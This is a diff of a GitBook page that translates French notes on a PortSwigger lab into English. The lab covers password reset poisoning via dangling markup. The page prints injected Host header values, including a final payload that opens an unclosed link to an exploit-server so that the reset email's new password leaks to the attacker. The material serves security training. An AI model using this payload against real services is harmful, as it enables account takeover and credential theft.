@@ -1,35 +1,54 @@
 ---
+description: >-
+  Poisoning of Password Reset via Dangling Markup notes for PortSwigger Web Security Academy labs, including exploitation workflow, payload testing, Burp Suite validation, and remediation context.
 icon: globe
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
+# Poisoning of Password Reset via Dangling Markup
 
-# Empoisonnement de la réinitialisation de mot de passe via dangling markup
-
-### Password reset poisoning via dangling markup
+### Password Reset Poisoning via Dangling Markup
 
 {% embed url="https://portswigger.net/web-security/host-header/exploiting/password-reset-poisoning/lab-host-header-password-reset-poisoning-via-dangling-markup" %}
 
-**Description du laboratoire**
+**Description of lab**
 
-Ce laboratoire est vulnérable à un **password reset poisoning via dangling markup**.\
-En exploitant une mauvaise gestion du HTML dans l’email de réinitialisation, il est possible de détourner le lien envoyé à un utilisateur et de récupérer son nouveau mot de passe.
+This lab is vulnerable to a **password reset poisoning via dangling markup**. \
+By using the wrong HTML management in the reset email, it is possible to divert the link sent to a user and retrieve his new password.
 
-**Objectif :** se connecter au compte de **carlos**.
+**Objective:** log in to **carlos account**.
 
-**Identifiants fournis :**
+**Provided credentials:**
 
-* Utilisateur : `wiener`
-* Mot de passe : `peter`
+* User: `wiener`
+* Password: `peter`
 
 <figure><img src="../../.gitbook/assets/{53BF6076-1161-46BC-92F4-BEDB5A2B8F23}.png" alt=""><figcaption></figcaption></figure>
 
-Tous les emails peuvent être consultés via le client mail du **serveur d’exploitation**.
+All emails can be viewed via the email client of the operating server**.
 
 <figure><img src="../../.gitbook/assets/{83863EFF-544D-4553-9304-A5BE4598E57E}.png" alt=""><figcaption></figcaption></figure>
 
 **Observation initiale**
 
-Une fonctionnalité de réinitialisation de mot de passe est disponible.\
-Après la demande, un email HTML est envoyé avec le contenu suivant :
+A password reset feature is available. \
+After the request, an HTML email is sent with the following content:
 
 {% code overflow="wrap" %}
 ```http
@@ -37,36 +56,36 @@ Après la demande, un email HTML est envoyé avec le contenu suivant :
 ```
 {% endcode %}
 
-Le lien de connexion est construit dynamiquement à partir de l’en-tête **Host** de la requête.
+The connection link is built dynamically from the **Host** header of the query.
 
-**Analyse du comportement**
+**Behavioral analysis**
 
-Si l’on modifie l’en-tête Host pour y inclure un port arbitraire :
+If you change the Host header to include an arbitrary port:
 
 ```http
 Host: 0a2e00ee040867fe812cd4f900e700cb.web-security-academy.net:1234
 ```
 
-Le port est correctement reflété dans l’email reçu.\
-Cela confirme que la valeur de **Host** est intégrée sans validation stricte dans le HTML de l’email.
+The port is correctly reflected in the email received. \
+This confirms that the value of **Host** is embedded without strict validation in the HTML of the email.
 
 <figure><img src="../../.gitbook/assets/{44D69839-06A8-496E-864D-14534E60BC53}.png" alt=""><figcaption></figcaption></figure>
 
 **Exploitation via dangling markup**
 
-On injecte ensuite une valeur Host contenant une apostrophe, ce qui permet de casser l’attribut HTML :
+A Host value containing an apostrophe is then injected, thus breaking the HTML attribute:
 
 ```http
 Host: 0a2e00ee040867fe812cd4f900e700cb.web-security-academy.net:1234'HELLOO
 ```
 
-Le contenu est interprété par le client mail, ce qui indique une injection HTML exploitable.
+The content is interpreted by the email client, which indicates a usable HTML injection.
 
 <figure><img src="../../.gitbook/assets/{E94355E7-569F-4AFA-815B-811CBB438CA3}.png" alt=""><figcaption></figcaption></figure>
 
 **Payload final**
 
-On exploite ce comportement en ouvrant une balise `<a href>` sans la refermer correctement, afin que le reste du contenu de l’email (incluant le mot de passe) soit interprété comme faisant partie de l’URL :
+This behavior is exploited by opening a `<a href>` tag without closing it properly, so that the rest of the email content (including the password) is interpreted as part of the URL:
 
 ```http
 Host: 0a2e00ee040867fe812cd4f900e700cb.web-security-academy.net:1234' <a href="https://exploit-0aae00f3041e67018152d3fe010000c3.exploit-server.net/?
@@ -74,11 +93,11 @@ Host: 0a2e00ee040867fe812cd4f900e700cb.web-security-academy.net:1234' <a href="h
 
 <figure><img src="../../.gitbook/assets/{B8A53E26-D351-439C-828E-0CE50E6139EB}.png" alt=""><figcaption></figcaption></figure>
 
-**Résultat**
+**Result**
 
-Lorsque l’email est généré et envoyé à **carlos**, le client mail interprète le HTML injecté.\
-Le nouveau mot de passe est alors inclus dans l’URL et transmis automatiquement au **serveur d’exploitation**.
+When email is generated and sent to **carlos**, the email client interprets the injected HTML. \
+The new password is then included in the URL and transmitted automatically to the operating **server**.
 
-Le mot de passe de Carlos est récupéré depuis les logs du serveur, ce qui permet de se connecter à son compte et de valider le laboratoire.
+Carlos' password is retrieved from the server logs, which allows you to log in to his account and validate the lab.
 
 <figure><img src="../../.gitbook/assets/{C488527E-7DDB-42FE-992B-31362FBF8064}.png" alt=""><figcaption></figcaption></figure>
